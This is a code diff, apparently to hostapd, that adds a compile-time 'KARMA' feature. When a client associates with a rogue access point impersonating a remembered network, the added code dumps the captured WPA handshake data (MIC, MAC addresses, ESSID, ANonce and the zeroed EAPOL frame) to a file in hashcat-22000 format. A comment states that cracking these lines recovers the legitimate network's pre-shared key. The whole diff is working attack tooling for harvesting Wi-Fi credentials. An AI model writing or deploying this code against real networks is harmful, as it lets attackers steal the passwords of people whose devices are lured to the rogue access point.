@@ -1848,6 +1848,63 @@ void wpa_receive(struct wpa_authenticator *wpa_auth,
 			goto out;
 		}
 		random_add_randomness(key->key_nonce, WPA_NONCE_LEN);
+#ifdef CONFIG_KARMA
+		/* Karma WPA-handshake dump: append a hashcat-22000 line on M2
+		 * reception. Format:
+		 *   WPA*02*<MIC>*<MAC_AP>*<MAC_CLIENT>*<ESSID>*<ANONCE>*<EAPOL>*00
+		 * EAPOL is the M2 frame as received with the MIC field zeroed
+		 * (per hashcat-22000 spec). Cracking M2 yields the legitimate
+		 * network's PSK when karma'd clients try to associate with their
+		 * remembered SSID. */
+		if (wpa_auth->conf.karma_wpaout &&
+		    wpa_auth->conf.karma_wpaout[0] &&
+		    mic_len > 0 && data_len >= sizeof(*hdr) + sizeof(*key) + mic_len) {
+			FILE *f = fopen(wpa_auth->conf.karma_wpaout, "a");
+			if (!f) {
+				wpa_printf(MSG_ERROR,
+					   "KARMA: Failed to open wpaout file '%s'",
+					   wpa_auth->conf.karma_wpaout);
+			} else {
+				const u8 *spa = wpa_auth_get_spa(sm);
+				char mic_hex[2 * WPA_EAPOL_KEY_MIC_MAX_LEN + 1];
+				char anonce_hex[2 * WPA_NONCE_LEN + 1];
+				char ssid_hex[2 * SSID_MAX_LEN + 1];
+				size_t mic_off = sizeof(*hdr) + sizeof(*key);
+				u8 *eapol_buf;
+				char *eapol_hex;
+
+				wpa_snprintf_hex(mic_hex, sizeof(mic_hex),
+						 mic, mic_len);
+				wpa_snprintf_hex(anonce_hex, sizeof(anonce_hex),
+						 sm->ANonce, WPA_NONCE_LEN);
+				wpa_snprintf_hex(ssid_hex, sizeof(ssid_hex),
+						 wpa_auth->conf.ssid,
+						 wpa_auth->conf.ssid_len);
+
+				eapol_buf = os_malloc(data_len);
+				eapol_hex = os_malloc(2 * data_len + 1);
+				if (eapol_buf && eapol_hex) {
+					os_memcpy(eapol_buf, data, data_len);
+					/* Zero the MIC field in our copy of the
+					 * EAPOL frame (hashcat-22000 spec). */
+					os_memset(eapol_buf + mic_off, 0, mic_len);
+					wpa_snprintf_hex(eapol_hex,
+							 2 * data_len + 1,
+							 eapol_buf, data_len);
+					fprintf(f,
+						"WPA*02*%s*%02x%02x%02x%02x%02x%02x*%02x%02x%02x%02x%02x%02x*%s*%s*%s*00\n",
+						mic_hex,
+						MAC2STR(wpa_auth->addr),
+						MAC2STR(spa),
+						ssid_hex, anonce_hex,
+						eapol_hex);
+				}
+				os_free(eapol_buf);
+				os_free(eapol_hex);
+				fclose(f);
+			}
+		}
+#endif /* CONFIG_KARMA */
 		if (sm->group->reject_4way_hs_for_entropy) {
 			/*
 			 * The system did not have enough entropy to generate
